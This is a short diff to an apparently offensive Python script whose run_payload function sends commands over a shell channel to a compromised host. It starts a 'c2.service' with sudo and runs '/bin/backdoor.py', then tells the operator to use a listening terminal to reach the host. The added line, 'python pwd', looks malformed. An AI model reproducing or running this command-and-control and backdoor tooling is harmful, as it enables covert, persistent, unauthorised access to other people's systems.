@@ -51,6 +51,8 @@ def run_payload(shell_channel):
     time.sleep(2)
     send_command(shell_channel, b"sudo systemctl start c2.service\n")
     time.sleep(1)
+    send_command(shell_channel, b"python pwd")
+    time.sleep(1)
     send_command(shell_channel, b"python /bin/backdoor.py")
     print("Payload has run, use the listening terminal to access host. ]")
     time.sleep(3)
